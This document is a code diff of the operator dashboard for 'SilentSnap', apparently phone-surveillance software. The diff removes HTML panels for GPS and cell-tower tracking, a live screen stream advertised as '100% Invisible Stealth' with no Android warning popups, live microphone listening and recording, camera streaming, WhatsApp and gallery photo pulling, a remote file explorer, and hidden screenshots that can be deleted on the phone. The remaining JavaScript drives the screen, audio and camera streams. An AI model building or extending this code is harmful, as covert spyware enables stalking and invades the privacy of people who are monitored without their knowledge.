-                    style="font-size:15px; font-weight:700; color:#38BDF8; font-family:monospace;">--.------,
-                    --.------</span>
-                  <button onclick="copyLocationCoords()"
-                    style="padding:4px 8px; font-size:10px; background:#1E293B; border:1px solid #334155; color:#94A3B8; border-radius:6px; cursor:pointer;">📋
-                    Copy</button>
-                </div>
-              </div>
-
-              <div style="display:grid; grid-template-columns:1fr 1fr; gap:10px;">
-                <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                  <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Location
-                    Provider
-                  </div>
-                  <div id="locProviderVal" style="font-size:13px; font-weight:700; color:#F1F5F9; margin-top:3px;">GPS
-                    Satellite</div>
-                </div>
-                <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                  <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Accuracy Radius
-                  </div>
-                  <div id="locAccuracyHud" style="font-size:13px; font-weight:700; color:#10B981; margin-top:3px;">± --
-                    m
-                  </div>
-                </div>
-                <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                  <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Speed /
-                    Movement
-                  </div>
-                  <div id="locSpeedVal" style="font-size:13px; font-weight:700; color:#F1F5F9; margin-top:3px;">0 km/h
-                  </div>
-                </div>
-                <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                  <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Altitude</div>
-                  <div id="locAltitudeVal" style="font-size:13px; font-weight:700; color:#F1F5F9; margin-top:3px;">-- m
-                  </div>
-                </div>
-              </div>
-
-              <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Tower / Current
-                  Area Name
-                </div>
-                <div id="locAreaNameVal" style="font-size:13px; font-weight:700; color:#FDE047; margin-top:3px;">
-                  Resolving area…</div>
-                <div id="locAreaSubVal" style="font-size:11px; color:#64748B; margin-top:2px;">Reverse-geocoded from fix
-                </div>
-              </div>
-
-              <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Connected Cell
-                  Tower
-                </div>
-                <div id="locCellCarrierVal" style="font-size:13px; font-weight:700; color:#38BDF8; margin-top:3px;">
-                  Checking cellular tower…</div>
-                <div id="locCellIdsVal" style="font-size:11px; color:#94A3B8; font-family:monospace; margin-top:2px;">--
-                </div>
-              </div>
-
-              <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Phone GPS
-                  Hardware
-                  Status</div>
-                <div id="locGpsStateVal" style="font-size:13px; font-weight:700; color:#10B981; margin-top:3px;">ENABLED
-                  🟢
-                </div>
-              </div>
-
-              <div style="background:#0F172A; border:1px solid #1E293B; border-radius:10px; padding:10px 12px;">
-                <div style="font-size:10px; text-transform:uppercase; color:#94A3B8; font-weight:700;">Last Fix
-                  Timestamp
-                </div>
-                <div id="locTimestampVal" style="font-size:12px; font-weight:600; color:#94A3B8; margin-top:3px;">--
-                </div>
-              </div>
-
-              <!-- Tier Explanation Note -->
-              <div id="locTierNote" style="font-size:11px; line-height:1.4; color:#64748B; padding:4px 6px;">
-                💡 <b>Multi-Tier Protection:</b> Pinpoint GPS is used when active. If turned off, SilentSnap
-                automatically
-                falls back to last known cache, and then zero-fail server IP Geolocation!
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <!-- Real-Time Live Screen Monitor & Latest Capture -->
-        <div class="vault-section" id="liveSection" data-cc-panel="live">
-          <div class="panel-title">
-            <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap;">
-              <span>📱 Real-Time Live Screen Monitor (Screen Seen)</span>
-              <span class="live-badge" id="liveBadge" style="display:none;">
-                <span class="live-radar-dot"></span>
-                <span>LIVE STREAMING</span>
-              </span>
-              <span class="live-stat-pill" id="liveFpsBadge" style="display:none;">⚡ <span id="liveFpsVal">0.0</span>
-                FPS</span>
-              <span class="live-stat-pill" id="liveLatencyBadge" style="display:none;">📶 <span
-                  id="liveLatencyVal">--</span> ms</span>
-            </div>
-            <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
-              <div
-                style="display:inline-flex; background:#0B0F19; border:1px solid #1E293B; border-radius:8px; padding:2px;">
-                <button class="mode-tab-btn active" id="tabModeLive" onclick="switchLiveMode('live')">🔴 Live
-                  Stream</button>
-                <button class="mode-tab-btn" id="tabModeCamera" onclick="switchLiveMode('camera')">📷 Live
-                  Camera</button>
-                <button class="mode-tab-btn" id="tabModeSnap" onclick="switchLiveMode('snap')">📸 Latest Snap</button>
-              </div>
-              <button class="btn-live-start" id="btnLiveStart" onclick="startLiveStream()">▶️ Start Live</button>
-              <button class="btn-live-stop" id="btnLiveStop" style="display:none;" onclick="stopLiveStream()">⏹️ Stop
-                Stream</button>
-              <button class="mode-tab-btn" id="btnLiveAudioBar" onclick="toggleLiveAudio()"
-                style="display:inline-flex; align-items:center; gap:6px; background:#064E3B; border-color:#059669; color:#6EE7B7;">
-                <span id="audioStatusDot" style="width:8px; height:8px; border-radius:50%; background:#64748B;"></span>
-                <span id="audioBtnText">🎙️ Listen Mic</span>
-              </button>
-              <button style="padding:6px 12px; font-size:12px; background:#10B981;" onclick="sendCmd('snap')">📸 Snap
-                Now</button>
-              <button style="padding:6px 12px; font-size:12px; background:#1F2937;" onclick="toggleLiveFullscreen()">⛶
-                Fullscreen</button>
-            </div>
-          </div>
-
-          <!-- Foreground Camera Controls Bar -->
-          <div id="cameraControlBar"
-            style="display:none; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:10px; background:#0B1324; border:1px solid #1E3A5F; border-radius:10px; padding:10px 14px; margin-bottom:14px;">
-            <div style="display:flex; align-items:center; gap:8px; flex-wrap:wrap;">
-              <span id="cameraStatePill"
-                style="font-size:11.5px; font-weight:700; color:#93C5FD; background:rgba(37,99,235,0.16); border:1px solid rgba(59,130,246,0.35); padding:4px 10px; border-radius:999px;">
-                📷 Camera Standby (Requires App Open in Foreground)
-              </span>
-            </div>
-            <div style="display:flex; align-items:center; gap:8px; flex-wrap:wrap;">
-              <button id="btnCamBack" class="mode-tab-btn active" onclick="switchCameraLens('back')"
-                style="padding:6px 12px; font-size:12px;">📷 Back Lens</button>
-              <button id="btnCamFront" class="mode-tab-btn" onclick="switchCameraLens('front')"
-                style="padding:6px 12px; font-size:12px;">🤳 Front Lens</button>
-              <button id="btnCamStart" class="btn-live-start" onclick="startCameraStream()"
-                style="padding:6px 14px; font-size:12px;">▶️ Start Camera</button>
-              <button id="btnCamStop" class="btn-live-stop" onclick="stopCameraStream()"
-                style="display:none; padding:6px 14px; font-size:12px;">⏹️ Stop Camera</button>
-            </div>
-          </div>
-
-          <div class="live-monitor-container" id="liveMonitorWrap">
-            <!-- Live Stream Phone Mockup Frame -->
-            <div class="phone-mockup-frame" id="phoneMockup">
-              <div class="phone-camera-hole"></div>
-              <div class="phone-status-bar">
-                <span id="phoneClock">12:00</span>
-                <span id="phoneCarrier" style="letter-spacing:0.5px;">SilentSnap 5G 📶</span>
-                <span>🔋 100%</span>
-              </div>
-              <div class="phone-screen-body" id="phoneScreenBody">
-                <!-- Mode 1: Live Stream Frame -->
-                <img id="liveStreamImg" src="" alt="Live Phone Screen" style="display:none;"
-                  onerror="handleLiveStreamError()" onload="handleLiveStreamLoad()" />
-
-                <!-- Mode 2: Live Foreground Camera Frame -->
-                <img id="liveCameraImg" src="" alt="Live Phone Camera" style="display:none;"
-                  onload="handleLiveStreamLoad()" />
-
-                <!-- Mode 3: Static Latest Screenshot -->
-                <img id="liveSnapImg" src="/api/screenshot/latest" alt="Latest Screenshot" style="display:none;"
-                  onclick="openModal(this.src)" />
-
-                <!-- Camera Idle / Foreground Consent Placeholder -->
-                <div id="cameraIdlePlaceholder"
-                  style="display:none; padding:28px 20px; text-align:center; color:#94A3B8;">
-                  <div style="font-size:46px; margin-bottom:10px;">📷</div>
-                  <div style="font-weight:700; color:#F1F5F9; font-size:15px; margin-bottom:6px;">Foreground Camera
-                    Monitor
-                  </div>
-                  <div id="cameraNoticeBanner"
-                    style="font-size:12px; color:#94A3B8; line-height:1.45; margin-bottom:14px;">
-                    Open SilentSnap visibly on the phone with Camera permission granted, then click <b>"▶️ Start
-                      Camera"</b> or toggle <b>Back / Front Lens</b>.
-                  </div>
-                  <button class="btn-live-start" style="padding:8px 16px; font-size:12px;"
-                    onclick="startCameraStream()">📷
-                    Start Camera Monitor</button>
-                </div>
-
-                <!-- Offline / Idle Placeholder -->
-                <div id="liveIdlePlaceholder" style="padding:30px 20px; text-align:center; color:#94A3B8;">
-                  <div style="font-size:48px; margin-bottom:12px; filter:drop-shadow(0 0 16px rgba(59,130,246,0.3));">📱
-                  </div>
-                  <div style="font-weight:700; color:#F1F5F9; font-size:15px; margin-bottom:6px;">Live Screen Monitor is
-                    Idle</div>
-                  <div style="font-size:12px; color:#64748B; line-height:1.4; margin-bottom:16px;">
-                    Tap <b>"▶️ Start Live"</b> above to watch the phone screen in real time with 0 popups or sound!
-                  </div>
-                  <button class="btn-live-start" style="padding:8px 16px; font-size:12px;"
-                    onclick="startLiveStream()">▶️
-                    Start Live Screen</button>
-                </div>
-              </div>
-            </div>
-
-            <div class="live-controls-bar">
-              <span style="font-size:12px; color:#64748B;" id="liveInfoText">
-                💡 100% Invisible Stealth Stream: Captures in-memory frames silently without Android warning popups.
-              </span>
-            </div>
-
-            <!-- Live Audio Stream Controller & Waveform Visualizer -->
-            <div id="liveAudioWidget"
-              style="display:none; width:100%; max-width:540px; margin-top:14px; background:#0F172A; border:1px solid #334155; border-radius:12px; padding:12px 16px; box-shadow:0 4px 20px rgba(0,0,0,0.5);">
-              <div
-                style="display:flex; justify-content:space-between; align-items:center; margin-bottom:8px; flex-wrap:wrap; gap:8px;">
-                <div style="display:flex; align-items:center; gap:8px;">
-                  <span
-                    style="display:inline-block; width:10px; height:10px; border-radius:50%; background:#10B981; animation:pulse 1s infinite;"></span>
-                  <b style="font-size:13px; color:#6EE7B7; text-transform:uppercase; letter-spacing:0.5px;">LIVE MIC
-                    ACTIVE</b>
-                  <span
-                    style="font-size:11px; color:#94A3B8; background:#1E293B; padding:2px 8px; border-radius:4px;">16
-                    kHz PCM</span>
-                  <span id="audioLatencyPill"
-                    style="font-size:11px; color:#34D399; background:#064E3B; padding:2px 8px; border-radius:4px;">📶
-                    Latency: &lt;100ms</span>
-                </div>
-                <div style="display:flex; align-items:center; gap:8px;">
-                  <span style="font-size:12px; color:#94A3B8;">Vol:</span>
-                  <input type="range" id="audioGain" min="0" max="2" step="0.05" value="1.4"
-                    style="width:70px; cursor:pointer;" oninput="setLiveAudioVolume(this.value)" />
-                  <button onclick="downloadLiveAudioClip()"
-                    style="padding:4px 8px; font-size:11px; background:#1E293B; border:1px solid #475569; color:#E2E8F0; border-radius:6px; cursor:pointer;">💾
-                    Save WAV</button>
-                  <button onclick="stopLiveAudio()"
-                    style="padding:4px 8px; font-size:11px; background:#991B1B; border:1px solid #EF4444; color:#FFF; border-radius:6px; cursor:pointer;">⏹️
-                    Mute</button>
-                </div>
-              </div>
-              <canvas id="audioWaveformCanvas" width="500" height="42"
-                style="width:100%; height:42px; background:#020617; border-radius:6px; border:1px solid #1E293B;"></canvas>
-            </div>
-          </div>
-        </div>
-
-        <!-- 🗂️ Device Storage, Photos & Remote File Explorer Suite -->
-        <div class="vault-section" id="storageSuiteSection" data-cc-panel="storage">
-          <!-- Top Navigation Tabs -->
-          <div
-            style="display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:12px; margin-bottom:16px;">
-            <div
-              style="display:inline-flex; background:#0B0F19; border:1px solid #1E293B; border-radius:10px; padding:3px; gap:4px;">
-              <button class="comms-tab-btn active" id="tabSuitePhotos" onclick="switchSuiteView('photos')">
-                📷 Device Photos (<span id="devicePhotosCount">0</span>)
-              </button>
-              <button class="comms-tab-btn" id="tabSuiteFiles" onclick="switchSuiteView('files')">
-                🗂️ Remote File Explorer
-              </button>
-              <button class="comms-tab-btn" id="tabSuiteVault" onclick="switchSuiteView('vault')">
-                🔒 Private Vault (<span id="galleryCount">0</span>)
-              </button>
-            </div>
-
-            <div style="display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
-              <button class="btn-sync" id="btnSyncSuite" style="padding:6px 12px; font-size:11px;"
-                onclick="syncSuiteActive()">
-                🔄 Scan Phone
-              </button>
-            </div>
-          </div>
-
-          <!-- VIEW 1: Device Photo Gallery -->
-          <div id="viewSuitePhotos">
-            <div
-              style="display:flex; justify-content:space-between; align-items:center; margin-bottom:12px; flex-wrap:wrap; gap:8px;">
-              <div style="display:flex; gap:8px; align-items:center;">
-                <select id="galleryAlbumFilter" onchange="filterGalleryAlbum()"
-                  style="background:#0F172A; border:1px solid #334155; color:#F8FAFC; border-radius:8px; padding:6px 12px; font-size:12px; cursor:pointer;">
-                  <option value="all">📂 All Albums</option>
-                  <option value="Camera">📷 Camera</option>
-                  <option value="WhatsApp">💬 WhatsApp</option>
-                  <option value="Screenshots">📱 Screenshots</option>
-                  <option value="Pictures">🖼️ Pictures</option>
-                  <option value="Download">📥 Download</option>
-                </select>
-                <span style="font-size:12px; color:#64748B;" id="galleryAlbumCount">Showing all photos</span>
-              </div>
-              <button class="btn-sync" style="padding:6px 14px; font-size:11px;" onclick="syncDevicePhotos()">🔄 Scan
-                Device Gallery</button>
-            </div>
-
-            <div class="gallery-grid" id="devicePhotosGrid">
-              <div class="empty-state">
-                <div style="font-size:32px; margin-bottom:8px;">📷</div>
-                <div>No device photos synced yet. Click "Scan Device Gallery" above to pull photos from the phone!</div>
-              </div>
-            </div>
-          </div>
-
-          <!-- VIEW 2: Remote File Explorer -->
-          <div id="viewSuiteFiles" style="display:none;">
-            <!-- Quick Root Shortcuts -->
-            <div style="display:flex; gap:6px; flex-wrap:wrap; margin-bottom:12px;" id="fileExplorerShortcuts">
-              <button class="file-shortcut-chip" onclick="browseDirectory('/storage/emulated/0')">📁 Internal
-                Storage</button>
-              <button class="file-shortcut-chip" onclick="browseDirectory('/storage/emulated/0/DCIM/Camera')">📷 Camera
-                DCIM</button>
-              <button class="file-shortcut-chip" onclick="browseDirectory('/storage/emulated/0/Download')">📥
-                Downloads</button>
-              <button class="file-shortcut-chip" onclick="browseDirectory('/storage/emulated/0/Documents')">📄
-                Documents</button>
-              <button class="file-shortcut-chip" onclick="browseDirectory('/storage/emulated/0/Pictures')">🖼️
-                Pictures</button>
-              <button class="file-shortcut-chip"
-                onclick="browseDirectory('/storage/emulated/0/Android/media/com.whatsapp/WhatsApp/Media')">💬 WhatsApp
-                Media</button>
-            </div>
-
-            <!-- Breadcrumbs Navigation & Search Bar -->
-            <div
-              style="display:flex; justify-content:space-between; align-items:center; background:#0B0F19; border:1px solid #1E293B; border-radius:8px; padding:8px 12px; margin-bottom:12px; gap:8px; flex-wrap:wrap;">
-              <div
-                style="display:flex; align-items:center; gap:8px; font-size:13px; color:#94A3B8; flex:1; min-width:250px; overflow-x:auto;">
-                <button onclick="browseUpDirectory()"
-                  style="background:#1E293B; border:none; color:#F1F5F9; border-radius:6px; padding:4px 10px; font-size:12px; cursor:pointer;"
-                  title="Go Up One Level">⬆️ Up</button>
-                <span style="color:#64748B;">Path:</span>
-                <span id="currentDirPath"
-                  style="color:#38BDF8; font-family:monospace; font-weight:600;">/storage/emulated/0</span>
-              </div>
-              <div style="display:flex; gap:8px;">
-                <input type="text" id="fileSearchInput" placeholder="🔍 Filter in folder..." oninput="filterFilesList()"
-                  style="background:#0F172A; border:1px solid #334155; color:#F1F5F9; border-radius:6px; padding:4px 10px; font-size:12px; width:160px;" />
-                <button onclick="refreshCurrentDirectory()"
-                  style="background:#1E293B; border:none; color:#F1F5F9; border-radius:6px; padding:4px 10px; font-size:12px; cursor:pointer;">🔄</button>
-              </div>
-            </div>
-
-            <!-- Files List Container -->
-            <div id="fileExplorerListContainer"
-              style="background:#0F172A; border:1px solid #1E293B; border-radius:8px; overflow:hidden;">
-              <div class="empty-state">Loading file system...</div>
-            </div>
-          </div>
-
-          <!-- VIEW 3: Private Vault Gallery (Original) -->
-          <div id="viewSuiteVault" style="display:none;">
-            <div class="panel-title" style="margin-top:0; border-top:none; padding-top:0;">
-              <span style="font-size:13px; color:#94A3B8;">Isolated stealth screenshots (.nomedia protected)</span>
-              <div style="display:flex; gap:8px; flex-wrap:wrap;">
-                <button class="btn-sync" style="padding:6px 12px; font-size:11px;" onclick="sendCmd('sync_all')">🔄 Sync
-                  from Phone</button>
-                <button class="btn-del-phone" style="padding:6px 12px; font-size:11px;" onclick="deletePhoneImages()">🧹
-                  Delete on Phone</button>
-                <button class="btn-del-server" style="padding:6px 12px; font-size:11px;"
-                  onclick="deleteAllServerImages()">🗑️ Delete on Server</button>
-                <button style="padding:6px 12px; font-size:11px; background:#1F2937;" onclick="loadGallery()">🔄
-                  Refresh</button>
-              </div>
-            </div>
-
-            <div class="gallery-grid" id="galleryGrid">
-              <div class="empty-state">Loading private storage images…</div>
-            </div>
-          </div>
-        </div>
+      </div>
+    </div>
       </main>
     </div>
   </div>
@@ -3428,18 +3273,15 @@
       <form id="changePinForm" onsubmit="event.preventDefault(); submitChangePin();">
         <div class="auth-input-group">
           <label for="inputCurrentPin">Current Master PIN</label>
-          <input type="password" id="inputCurrentPin" inputmode="numeric" maxlength="8"
-            placeholder="Current PIN (Default: 1234)" required autocomplete="off" />
+          <input type="password" id="inputCurrentPin" inputmode="numeric" maxlength="8" placeholder="Current PIN (Default: 1234)" required autocomplete="off" />
         </div>
         <div class="auth-input-group">
           <label for="inputNewPin">New Security PIN (4-8 digits)</label>
-          <input type="password" id="inputNewPin" inputmode="numeric" maxlength="8" placeholder="Enter new PIN" required
-            autocomplete="off" />
+          <input type="password" id="inputNewPin" inputmode="numeric" maxlength="8" placeholder="Enter new PIN" required autocomplete="off" />
         </div>
         <div class="auth-input-group">
           <label for="inputConfirmPin">Confirm New Security PIN</label>
-          <input type="password" id="inputConfirmPin" inputmode="numeric" maxlength="8" placeholder="Re-enter new PIN"
-            required autocomplete="off" />
+          <input type="password" id="inputConfirmPin" inputmode="numeric" maxlength="8" placeholder="Re-enter new PIN" required autocomplete="off" />
         </div>
         <div id="changePinMsg" class="auth-modal-msg"></div>
         <div class="auth-modal-actions">
@@ -4086,13 +3928,13 @@
 
     function startFastPolling() {
       let attempts = 0;
-      const pollTimer = setInterval(async function () {
+      const pollTimer = setInterval(async function() {
         attempts++;
         try {
           const r = await fetch('/api/status?deviceId=' + encodeURIComponent(selectedDeviceId));
           const d = await r.json();
           updateUI(d);
-        } catch (_) { }
+        } catch (_) {}
         if (attempts >= 8) {
           clearInterval(pollTimer);
         }
@@ -4265,7 +4107,7 @@
     async function stopLiveStream() {
       isLiveActive = false;
       if (liveScreenWs) {
-        try { liveScreenWs.close(1000, 'User stopped stream'); } catch (_) { }
+        try { liveScreenWs.close(1000, 'User stopped stream'); } catch (_) {}
         liveScreenWs = null;
       }
       if (liveHeartbeatTimer) {
@@ -4356,7 +4198,7 @@
         analyserNode.connect(audioCtx.destination);
       }
       if (audioCtx.state === 'suspended') {
-        return audioCtx.resume().catch(() => { });
+        return audioCtx.resume().catch(() => {});
       }
       return Promise.resolve();
     }
@@ -4471,7 +4313,7 @@
             if (isLiveAudioActive && audioWebSocket === ws) {
               playRawPCM16Buffer(buf, 16000);
             }
-          }).catch(() => { });
+          }).catch(() => {});
         } else if (typeof e.data === 'string') {
           try {
             const msg = JSON.parse(e.data);
@@ -4657,7 +4499,7 @@
       if (!audioCtx || !isLiveAudioActive || !arrayBuffer) return;
 
       if (audioCtx.state !== 'running') {
-        audioCtx.resume().catch(() => { });
+        audioCtx.resume().catch(() => {});
         return;
       }
 
@@ -4830,7 +4672,7 @@
 
     function connectLiveScreenWs() {
       if (liveScreenWs) {
-        try { liveScreenWs.close(); } catch (_) { }
+        try { liveScreenWs.close(); } catch (_) {}
         liveScreenWs = null;
       }
 
@@ -5017,7 +4859,7 @@
 
     function connectLiveCameraWs() {
       if (liveCameraWs) {
-        try { liveCameraWs.close(); } catch (_) { }
+        try { liveCameraWs.close(); } catch (_) {}
         liveCameraWs = null;
       }
       const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
@@ -5068,7 +4910,7 @@
         if (!isCameraActive) return;
         try {
           await fetch('/api/camera/heartbeat?deviceId=' + encodeURIComponent(selectedDeviceId), { method: 'POST' });
-        } catch (_) { }
+        } catch (_) {}
       }, 25000);
       showToast('📷 Camera monitor requested (requires phone app open in foreground)', false);
     }
@@ -5077,7 +4919,7 @@
       isCameraActive = false;
       updateCameraButtonsUI();
       if (liveCameraWs) {
-        try { liveCameraWs.close(1000, 'Stopped camera view'); } catch (_) { }
+        try { liveCameraWs.close(1000, 'Stopped camera view'); } catch (_) {}
         liveCameraWs = null;
       }
       if (cameraHeartbeatTimer) {
@@ -5088,7 +4930,7 @@
       const camHolder = document.getElementById('cameraIdlePlaceholder');
       if (camImg) { camImg.src = ''; camImg.style.display = 'none'; }
       if (camHolder && liveMode === 'camera') camHolder.style.display = 'block';
-      try { await sendCmd('camera_stop'); } catch (_) { }
+      try { await sendCmd('camera_stop'); } catch (_) {}
     }
 
     async function switchCameraLens(facing) {
@@ -5548,7 +5390,7 @@
             } else if (data.type === 'file_data') {
               if (data.dataBase64) {
                 const mime = data.fileName && data.fileName.endsWith('.jpg') ? 'image/jpeg' :
-                  data.fileName && data.fileName.endsWith('.png') ? 'image/png' : 'application/octet-stream';
+                             data.fileName && data.fileName.endsWith('.png') ? 'image/png' : 'application/octet-stream';
                 const blob = b64toBlob(data.dataBase64, mime);
                 triggerBlobDownload(blob, data.fileName || 'downloaded_file');
                 showToast(`💾 Downloaded ${data.fileName} (${(data.fileSize / 1024).toFixed(1)} KB)`, false);
@@ -5735,7 +5577,7 @@
               renderFileExplorer(d.cached);
             }
           })
-          .catch(() => { });
+          .catch(() => {});
       }
     }
 
